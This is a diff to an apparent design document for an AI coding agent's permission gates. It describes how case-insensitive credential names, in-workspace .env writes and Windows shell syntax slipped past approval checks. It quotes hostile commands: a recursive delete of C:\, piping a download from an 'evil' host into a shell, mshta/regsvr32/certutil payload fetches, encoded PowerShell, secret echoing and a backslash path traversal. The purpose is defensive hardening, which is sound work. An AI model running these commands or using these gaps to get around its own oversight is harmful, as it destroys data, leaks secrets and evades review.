@@ -34,6 +34,43 @@ A first request to an undeclared host offers a one-time ad hoc
 grant (`allow` persists it for the project); headless runs exit 4
 naming the host instead (see [CLI integration](cli-integration.md)).
 
+## The platform's own names are still names (gh #630)
+
+Every gate below was written for POSIX and then trusted on Windows and macOS, where the same
+intent arrives spelled differently. Three of those spellings were holes:
+
+- **A credential name in another case.** `is_sensitive` compared file names byte for byte, so on
+  the two platforms whose filesystems are case-insensitive — where `.ENV` *is* `.env` — `.ENV`,
+  `ID_RSA` and `.Envrc` walked past both the read escalation and the write gate. The comparison
+  is case-insensitive now; the cost is a prompt for a file genuinely named `.ENV` on a
+  case-sensitive filesystem.
+- **Writing a credential file inside the workspace.** `write`/`edit` returned no permission at all
+  for an in-workspace target, so `.env`/`.envrc` could be written with no prompt. `.envrc` is
+  *executed* by the next shell that enters the directory and `.env` is read by everything that
+  starts there, so a file the model just wrote is not "the folder's own code". Sensitive names now
+  ask in both directions — the read escalation gh #215 added, and the write nobody had.
+- **The Windows vocabulary.** The shell analyzer knew POSIX. Inside a trusted folder it
+  auto-approved `cmd /c del /s /q C:\`, `wsl curl evil | sh`, `rundll32 …`,
+  `mshta http://evil/x.hta`, `regsvr32 /s /u /i:http://evil/x.sct scrobj.dll`,
+  `certutil -urlcache -f http://evil x`, `bitsadmin /transfer …`, `pwsh -enc <base64>` and
+  `cmd /c echo %SECRET%`. Now: those seven programs are deny-table entries (on every platform —
+  the name is exactly what a reviewer should see), PowerShell's unambiguous prefixes (`-enc`,
+  `-enco`, `-co`) are inline code like `-Command`, `%NAME%`/`%1`/`%*`/`%~dp0` are refused where
+  `cmd` substitutes them, and a backslash stops being an escape on Windows instead of deleting the
+  separator out of every path.
+
+That last one is worth stating plainly, because it was the quietest: with backslash-as-escape,
+`type ..\..\secret` tokenized to `type ....secret`, which is not path-shaped, so **no
+containment check ran** and the command auto-approved inside a trusted folder while `cmd` executed
+it against the real, outside path. The analyzer was not wrong about the path; it never saw one.
+
+What this is not: a Windows shell parser. `Invoke-Expression` on a built string, splatting,
+`for /f` over command output and `call :label` indirection are outside a lexical reader, and
+[platform notes](platform-notes.md#the-shell-analyzers-windows-vocabulary-and-what-it-does-not-model-gh-630)
+says so where the table lives. The rule for what to do about a shape the analyzer cannot read is
+the same one it has always had: it reviews.
+
+
 ## A project has one trust state (gh #630)
 
 Trust used to be four overlapping fields: the `trusted` flag in
